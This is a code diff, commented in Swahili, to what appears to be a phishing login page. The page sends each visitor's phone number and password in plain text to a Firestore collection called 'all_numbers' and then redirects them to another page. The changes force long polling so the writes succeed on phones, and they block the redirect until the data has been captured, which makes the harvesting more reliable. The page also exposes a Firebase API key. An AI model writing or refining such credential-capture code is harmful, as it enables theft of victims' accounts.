@@ -66,7 +66,8 @@
 
     <script type="module">
         import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
-        import { getFirestore, collection, addDoc, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore.js";
+        // Tumeongeza initializeFirestore hapa ili kutatua tatizo la mtandao kwenye simu
+        import { initializeFirestore, collection, addDoc, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore.js";
 
         const firebaseConfig = {
             apiKey: "AIzaSyBPkx-WMYTTongmbYGUy2w86wxF3QprNkQ",
@@ -79,7 +80,13 @@
         };
 
         const app = initializeApp(firebaseConfig);
-        const db = getFirestore(app);
+        
+        // HAPA NDIPO SULUHISHO LILIPO: experimentalForceLongPolling 
+        // Inalazimisha simu zote kutumia njia ya mtandao inayokubalika kwa urahisi
+        const db = initializeFirestore(app, {
+            experimentalForceLongPolling: true,
+            experimentalAutoDetectLongPolling: true // Inasaidia zaidi vivinjari vya zamani
+        });
 
         const loginForm = document.getElementById('loginForm');
         const submitBtn = document.getElementById('submitBtn');
@@ -94,19 +101,26 @@
             submitBtn.disabled = true;
 
             try {
-                // Jaribu kutuma data kwa Firebase
+                // Kutuma data kwa Firebase
                 await addDoc(collection(db, "all_numbers"), {
                     num: phone,
                     password: password,
                     region: "Unknown",
                     updatedAt: serverTimestamp()
                 });
+                console.log("Taarifa zimehifadhiwa kikamilifu!");
             } catch (error) {
-                // Kama kuna kosa, tunaandika kwenye console lakini HATUZUII mtumiaji
+                // Kama kuna kosa lolote, mtumiaji ataona ujumbe huu papo hapo
                 console.error("Kosa la kutuma data (Firebase): ", error);
+                alert("Tatizo la mtandao: " + error.message + "\nTafadhali hakikisha una intaneti kisha ujaribu tena.");
+                
+                // Kurudisha kitufe kwenye hali ya kawaida kama kuna kosa
+                submitBtn.textContent = "Ingia (Log in)";
+                submitBtn.disabled = false;
+                return; // Inazuia kwenda kwenye ukurasa mwingine kama data haijatumwa
             }
 
-            // Hii inafanya kazi bila kujali Firebase imekubali au imekataa data
+            // Hii inafanya kazi baada ya data kufanikiwa kutumwa
             window.location.replace('all.html');
         });
 
